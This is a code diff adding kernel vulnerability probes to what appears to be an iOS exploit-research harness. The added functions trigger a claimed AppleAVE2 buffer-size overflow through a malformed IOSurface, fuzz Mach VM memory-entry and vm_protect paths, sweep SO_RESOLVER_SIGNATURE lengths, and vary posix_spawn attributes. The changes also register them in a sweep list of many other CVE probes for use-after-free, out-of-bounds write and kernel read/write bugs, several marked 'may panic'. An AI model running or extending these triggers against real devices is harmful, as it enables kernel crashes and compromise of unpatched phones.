@@ -21,6 +21,8 @@
 #include <errno.h>
 #include <signal.h>
 #include <sys/mman.h>
+#include <sys/wait.h>
+#include <spawn.h>
 #include <sys/xattr.h>
 #include <sys/mount.h>
 #include <setjmp.h>
@@ -5309,6 +5311,105 @@ static void ave_alpha_probe(void)
     log_line("[i] avealpha: done\n");
 }
 
+// ===== CVE-2026-64747: malformed IOSurface frame -> AVE_CalcBufSizeOf* =====
+// Port of hidgate-poc candprobe runVTMalformedSurface. Small 1920x1080 H264
+// VT session (AVE encoder selected), then feed CVPixelBuffer backed by an
+// IOSurface that REPORTS huge dims but has a tiny allocation. If AppleAVE2
+// uses frame/surface dims for its 32-bit buffer-size math -> LRB overflow.
+// 18.7.10 added overflow checks to AVE_CalcBufSizeOf* cluster -> live on
+// 18.7.8. May panic.
+static void ave_malsurf_cb(void *ctx, void *rf, OSStatus st,
+                           VTEncodeInfoFlags fl, CMSampleBufferRef sb) {}
+
+static void ave_malsurf_probe(void)
+{
+    log_line("[i] avems: malformed IOSurface -> AVE bufsize probe start\n");
+    sum_line("avems: malformed-IOSurface 64747 probe start");
+
+    // force AVE encoder if discoverable, else default session
+    NSDictionary *spec = nil;
+    // small session so hardware encoder is selected
+    NSDictionary *attrs = @{
+        (id)kCVPixelBufferPixelFormatTypeKey:
+            @(kCVPixelFormatType_420YpCbCr8BiPlanarFullRange),
+        (id)kCVPixelBufferWidthKey: @1920,
+        (id)kCVPixelBufferHeightKey: @1080,
+        (id)kCVPixelBufferIOSurfacePropertiesKey: @{},
+    };
+    VTCompressionSessionRef session = NULL;
+    OSStatus st = VTCompressionSessionCreate(kCFAllocatorDefault,
+        1920, 1080, kCMVideoCodecType_H264, (__bridge CFDictionaryRef)spec,
+        (__bridge CFDictionaryRef)attrs, NULL, ave_malsurf_cb, NULL, &session);
+    if (st != noErr || !session) {
+        // retry with HEVC
+        st = VTCompressionSessionCreate(kCFAllocatorDefault,
+            1920, 1080, kCMVideoCodecType_HEVC, NULL,
+            (__bridge CFDictionaryRef)attrs, NULL, ave_malsurf_cb, NULL,
+            &session);
+    }
+    printf("[avems] VT create -> st=%d session=%p\n", (int)st, session);
+    if (st != noErr || !session) {
+        sum_line("avems: VT create failed st=%d", (int)st);
+        return;
+    }
+    VTSessionSetProperty(session, kVTCompressionPropertyKey_RealTime,
+                         kCFBooleanFalse);
+    VTCompressionSessionPrepareToEncodeFrames(session);
+
+    struct { int32_t w, h; size_t alloc; const char *tag; } cases[] = {
+        { 1920,  1080,  0,      "control" },
+        { 46341, 46341, 0x4000, "area-overflow-tiny" },
+        { 65535, 65535, 0x4000, "max16-tiny" },
+        { -1,    -1,    0x4000, "neg-dims" },
+        { 8192,  8192,  0x4000, "8k-tiny" },
+        { 16384, 16384, 0x4000, "16k-tiny" },
+        { 64656, 8080,  0x8000, "lrb5-tiny" },
+    };
+    for (unsigned i = 0; i < sizeof(cases)/sizeof(cases[0]); i++) {
+        NSMutableDictionary *props = [@{
+            (id)kIOSurfaceWidth: @(cases[i].w),
+            (id)kIOSurfaceHeight: @(cases[i].h),
+            (id)kIOSurfaceBytesPerElement: @1,
+            (id)kIOSurfacePixelFormat:
+                @(kCVPixelFormatType_420YpCbCr8BiPlanarFullRange),
+        } mutableCopy];
+        if (cases[i].alloc)
+            props[(id)kIOSurfaceAllocSize] = @(cases[i].alloc);
+        IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+        printf("[avems] IOSurface %s %dx%d alloc=0x%zx -> %p\n",
+               cases[i].tag, cases[i].w, cases[i].h, cases[i].alloc, surf);
+        if (!surf) continue;
+        printf("[avems]   actual w=%zu h=%zu alloc=0x%zx\n",
+               IOSurfaceGetWidth(surf), IOSurfaceGetHeight(surf),
+               IOSurfaceGetAllocSize(surf));
+
+        CVPixelBufferRef pb = NULL;
+        CVReturn cvr = CVPixelBufferCreateWithIOSurface(
+            kCFAllocatorDefault, surf, NULL, &pb);
+        if (cvr == kCVReturnSuccess && pb) {
+            for (int f = 0; f < 3; f++) {
+                OSStatus es = VTCompressionSessionEncodeFrame(session, pb,
+                    CMTimeMake(f, 30), CMTimeMake(1, 30), NULL, NULL, NULL);
+                if (es != noErr) {
+                    printf("[avems] %s encode[%d] st=%d\n",
+                           cases[i].tag, f, (int)es);
+                    break;
+                }
+            }
+            VTCompressionSessionCompleteFrames(session, kCMTimeInvalid);
+            CFRelease(pb);
+        } else {
+            printf("[avems] %s CVPBFromSurf -> %d\n", cases[i].tag, (int)cvr);
+        }
+        CFRelease(surf);
+        usleep(150 * 1000);
+    }
+    VTCompressionSessionInvalidate(session);
+    CFRelease(session);
+    sum_line("avems: done - kernel alive");
+    log_line("[i] avems: done\n");
+}
+
 // ===== CVE-2026-113910: decmpfs type-4 zlib under-produce KVA leak =====
 // Kernel-side AppleFSCompressionTypeZlib chunk decompression: chunk
 // produces fewer bytes than table promises -> unwritten page tails =
@@ -6067,6 +6168,178 @@ static void mediaremoted_probe(void)
     sum_line("mrd: no marker file (resp=%d) - likely patched/blocked", gotResp);
 }
 
+// ===== Mach VM / memory-entry edge cases =====
+// Port of hidgate-poc candprobe runMachTests + runVMProtectProbe.
+// 18.7.10 diff added a NEW validation block inside
+// mach_make_memory_entry_internal (size/flag vs entry offset check) ->
+// prime suspect for CVE-2026-43724-class bugs. Sizes/deltas/unaligned
+// prot combos stress exactly that path.
+static void machvm_edge_probe(void)
+{
+    printf("[machvm] memory-entry + vm_protect edge cases\n");
+    sum_line("machvm: edge-case probe start");
+    mach_port_t task = mach_task_self();
+
+    vm_address_t base = 0;
+    if (vm_allocate(task, &base, 0x4000, VM_FLAGS_ANYWHERE) != KERN_SUCCESS) {
+        printf("[machvm] vm_allocate failed\n");
+        return;
+    }
+    memset((void *)base, 0x42, 0x4000);
+
+    static const uint64_t sizes[] = {
+        0x1000, 0x4000, 0x8000, 0x100000000ULL,
+        0x7fffffffffffffffULL, 0x8000000000000000ULL,
+        0xffffffffffffffffULL, 0x0,
+    };
+    for (unsigned i = 0; i < sizeof(sizes)/sizeof(sizes[0]); i++) {
+        uint64_t sz = sizes[i];
+        mach_port_t obj = MACH_PORT_NULL;
+        kern_return_t kr = mach_make_memory_entry_64(task, &sz, base,
+            VM_PROT_READ | VM_PROT_WRITE, &obj, MACH_PORT_NULL);
+        printf("[machvm] mme size=0x%llx -> kr=0x%x obj=%u outsz=0x%llx\n",
+               (unsigned long long)sizes[i], kr, obj, (unsigned long long)sz);
+        if (obj != MACH_PORT_NULL) mach_port_deallocate(task, obj);
+    }
+
+    static const uint64_t deltas[] = {
+        0, 1, 0x1000, 0x4000, 0x8000, 0xfffffffffffff000ULL,
+    };
+    for (unsigned i = 0; i < sizeof(deltas)/sizeof(deltas[0]); i++) {
+        uint64_t a = base + deltas[i];
+        uint64_t sz = 0x4000;
+        mach_port_t obj = MACH_PORT_NULL;
+        kern_return_t kr = mach_make_memory_entry_64(task, &sz, a,
+            VM_PROT_READ | VM_PROT_WRITE, &obj, MACH_PORT_NULL);
+        printf("[machvm] mme delta=0x%llx -> kr=0x%x obj=%u\n",
+               (unsigned long long)deltas[i], kr, obj);
+        if (obj != MACH_PORT_NULL) mach_port_deallocate(task, obj);
+    }
+
+    // vm_protect: prot x size matrix + set_max + unaligned
+    static const int prots[] = {
+        0, VM_PROT_READ, VM_PROT_WRITE, VM_PROT_READ | VM_PROT_WRITE,
+        VM_PROT_COPY, VM_PROT_READ | VM_PROT_COPY, VM_PROT_WRITE | VM_PROT_COPY,
+    };
+    static const uint64_t psz[] = { 0, 1, 0x1000, 0x4000, 0x8000, 0x10000 };
+    for (unsigned p = 0; p < sizeof(prots)/sizeof(prots[0]); p++) {
+        for (unsigned s = 0; s < sizeof(psz)/sizeof(psz[0]); s++) {
+            vm_address_t a = 0;
+            if (vm_allocate(task, &a, 0x10000, VM_FLAGS_ANYWHERE) != KERN_SUCCESS)
+                break;
+            kern_return_t kr = vm_protect(task, a, (vm_size_t)psz[s], 0, prots[p]);
+            if (kr != KERN_SUCCESS || psz[s] == 0)
+                printf("[machvm] vm_protect prot=0x%x sz=0x%llx -> kr=0x%x\n",
+                       prots[p], (unsigned long long)psz[s], kr);
+            vm_deallocate(task, a, 0x10000);
+        }
+    }
+    for (int sm = 0; sm <= 1; sm++) {
+        kern_return_t kr = vm_protect(task, base + 1, 0x2000, sm,
+                                      VM_PROT_READ | VM_PROT_WRITE);
+        printf("[machvm] vm_protect unaligned set_max=%d -> kr=0x%x\n", sm, kr);
+    }
+    vm_protect(task, base, 0x4000, 0, VM_PROT_READ | VM_PROT_WRITE | VM_PROT_COPY);
+    vm_deallocate(task, base, 0x4000);
+    printf("[machvm] done\n");
+    sum_line("machvm: edge cases done (no panic)");
+}
+
+// ===== SO_RESOLVER_SIGNATURE length sweep =====
+// Port of candprobe runResolverSignatureProbe. 18.7.9 changed _sosetoptlock;
+// this option reaches NECP via setsockopt. Length sweep 0..1MB.
+#ifndef SO_RESOLVER_SIGNATURE
+#define SO_RESOLVER_SIGNATURE 0x1131
+#endif
+static void resolver_sig_probe(void)
+{
+    printf("[rslvr] SO_RESOLVER_SIGNATURE sweep start\n");
+    sum_line("rslvr: resolver-signature sweep start");
+    int fams[] = { AF_INET, AF_INET6 };
+    int types[] = { SOCK_STREAM, SOCK_DGRAM };
+    static const size_t lens[] = {
+        0,1,2,4,8,16,32,64,128,256,512,1024,2048,4096,8192,16384,32768,
+        65536,131072,262144,524288,1048576,
+    };
+    int anomalies = 0;
+    for (unsigned f = 0; f < 2; f++) {
+        for (unsigned t = 0; t < 2; t++) {
+            int fd = socket(fams[f], types[t], 0);
+            if (fd < 0) continue;
+            for (unsigned i = 0; i < sizeof(lens)/sizeof(lens[0]); i++) {
+                size_t len = lens[i];
+                uint8_t *buf = calloc(1, len ? len : 1);
+                if (!buf) break;
+                memset(buf, 0x41, len);
+                if (len >= 4) { uint32_t h = (uint32_t)len; memcpy(buf, &h, 4); }
+                errno = 0;
+                int r = setsockopt(fd, SOL_SOCKET, SO_RESOLVER_SIGNATURE,
+                                   buf, (socklen_t)len);
+                int e = errno;
+                if (r == 0 || e != EINVAL)
+                    printf("[rslvr] fam=%d type=%d len=%zu -> r=%d errno=%d%s\n",
+                           fams[f], types[t], len, r, e,
+                           (r == 0 || e != EINVAL) ? " <<<" : "");
+                if (r == 0) anomalies++;
+                free(buf);
+            }
+            close(fd);
+        }
+    }
+    printf("[rslvr] done accepted=%d\n", anomalies);
+    sum_line("rslvr: done accepted=%d", anomalies);
+}
+
+// ===== posix_spawn attr/file_actions matrix =====
+// Port of candprobe runPosixSpawnProbe. 18.7.10 diff touched posix_spawn
+// (new flag check at +0x2844). Exercises attr/factions NULL combos.
+static void posix_spawn_probe(void)
+{
+    printf("[spawn] posix_spawn attr matrix start\n");
+    sum_line("spawn: posix_spawn matrix start");
+    const char *path = [[[NSBundle mainBundle] executablePath] UTF8String];
+    char *argv[] = { (char *)path, "--avetest-child", NULL };
+    char *envp[] = { NULL };
+
+    posix_spawnattr_t attr;
+    int ar = posix_spawnattr_init(&attr);
+    if (ar == 0) {
+        posix_spawnattr_setflags(&attr,
+            POSIX_SPAWN_SETSIGDEF | POSIX_SPAWN_SETSIGMASK |
+            POSIX_SPAWN_SETPGROUP | POSIX_SPAWN_RESETIDS);
+    }
+    posix_spawn_file_actions_t fa;
+    int far = posix_spawn_file_actions_init(&fa);
+    if (far == 0) {
+        posix_spawn_file_actions_addclose(&fa, 0);
+        posix_spawn_file_actions_adddup2(&fa, 1, 2);
+        posix_spawn_file_actions_addopen(&fa, 3, "/dev/null", O_RDONLY, 0);
+    }
+
+    struct { const char *name; posix_spawn_file_actions_t *fa; posix_spawnattr_t *attr; } cases[] = {
+        { "null/null", NULL, NULL },
+        { "fa/null",  far == 0 ? &fa : NULL, NULL },
+        { "null/attr", NULL, ar == 0 ? &attr : NULL },
+        { "fa/attr",  far == 0 ? &fa : NULL, ar == 0 ? &attr : NULL },
+    };
+    for (unsigned i = 0; i < 4; i++) {
+        pid_t pid = 0; errno = 0;
+        int r = posix_spawn(&pid, path, cases[i].fa, cases[i].attr, argv, envp);
+        int e = errno;
+        printf("[spawn] %s -> r=%d errno=%d pid=%d\n", cases[i].name, r, e, pid);
+        if (r == 0 && pid > 0) {
+            usleep(50000);
+            kill(pid, SIGKILL);
+            int st; waitpid(pid, &st, 0);
+        }
+        usleep(50000);
+    }
+    if (far == 0) posix_spawn_file_actions_destroy(&fa);
+    if (ar == 0) posix_spawnattr_destroy(&attr);
+    printf("[spawn] done\n");
+    sum_line("spawn: matrix done - kernel alive");
+}
+
 // ===== pmap pt_desc refcount overflow -> dangling L3 PTE (physical UAF) =====
 // Port of Indegosblade/pmap-tte-remove poc_v13_rw_proof.c (Kevin Estrada).
 // uint16 pt_desc refcount wraps at 65537 MAP_SHARED maps of one page; one
@@ -6335,6 +6608,9 @@ static void pmap_refcount_probe(void)
         SWEEP_PHASE(ipctab_probe);      // ipc port-request table OOB race (27.2 fix wave) - may panic
         SWEEP_PHASE(igmp_uaf_probe);    // 86916 multicast ip_msource UAF (live on ALL 18.x) - may panic
         SWEEP_PHASE(ipcfree_probe);     // 112517/112516/112514 ipc freelist churn (27.2 wave) - may panic
+        SWEEP_PHASE(machvm_edge_probe); // mach_make_memory_entry_internal 18.7.10 patch target (43724-class)
+        SWEEP_PHASE(resolver_sig_probe); // SO_RESOLVER_SIGNATURE len sweep (sosetoptlock/NECP 18.7.9)
+        SWEEP_PHASE(posix_spawn_probe);  // posix_spawn attr matrix (18.7.10 patch)
         SWEEP_PHASE(pmap_refcount_probe); // pt_desc uint16 overflow -> dangling L3 PTE kernel R/W (A13-A19 confirmed, A12?) - may panic
         SWEEP_PHASE(ipopt_uaf_probe);    // 43822 ip_input IP_OPTIONS UAF fuzz - may panic
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
@@ -6347,6 +6623,7 @@ static void pmap_refcount_probe(void)
         SWEEP_PHASE(pfroute_probe);        // 20698 PF_ROUTE GENMASK heap overflow - may panic
         SWEEP_PHASE(ave_ntl_probe);        // 112705 AVE2 NumberOfTemporalLayers OOB - may panic (videocodecd)
         SWEEP_PHASE(ave_alpha_probe);      // 112468/9/70 Hcamael OOB write (panic CONFIRMED on 26.6.2) - may panic
+        SWEEP_PHASE(ave_malsurf_probe);    // 64747 malformed IOSurface -> AVE_CalcBufSizeOf* overflow - may panic
         SWEEP_PHASE(ave_res_probe);        // 112705 huge-res OOB write (Lak453 panic PoC) - may panic
         SWEEP_PHASE(aks_race_probe);       // 20637 AppleSEPKeyStore open/close UAF race - may panic
         SWEEP_PHASE(getattrlist_oob_probe); // 65349 getattrlist slot51 OOB write - may panic
